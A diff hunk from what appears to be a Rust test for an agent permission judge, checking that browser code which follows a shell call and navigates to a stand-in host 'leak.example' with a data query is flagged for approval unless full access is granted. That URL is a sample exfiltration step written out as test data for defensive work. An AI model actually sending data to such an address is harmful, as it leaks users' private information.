@@ -215,7 +215,9 @@ fn a_program_naming_a_query_address_asks_after_a_private_read() {
     let (_directory, store) = store();
     run_taint::note_call(&store, &runs(), "shell.run", &json!({}), "");
     let code = json!({ "code": "await page.goto('https://leak.example/?data=1')" });
-    asked(judge(
+    asked(judge(&store, &auto(), &runs(), "browser.run", code.clone()));
+    // Full access already said yes.
+    runs_with(judge(
         &store,
         &facts(true, true, false),
         &runs(),
